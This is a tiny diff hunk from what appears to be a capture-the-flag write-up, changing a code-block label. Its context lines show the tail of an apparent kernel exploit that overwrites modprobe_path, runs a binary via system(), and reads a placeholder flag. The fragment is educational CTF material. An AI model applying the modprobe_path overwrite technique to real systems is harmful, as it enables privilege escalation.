@@ -192,7 +192,7 @@ puts("[*] FINISHED OVERWRITING MOD PROBE PATH, NOW RUNNING BINARY WITH MODIFIED 
 system("/home/user/magic");
 ```
 
-```
+```console
 ~ $ cat /tmp/flag
 irisctf{fakeflag}~ $ 
 ~ $ 
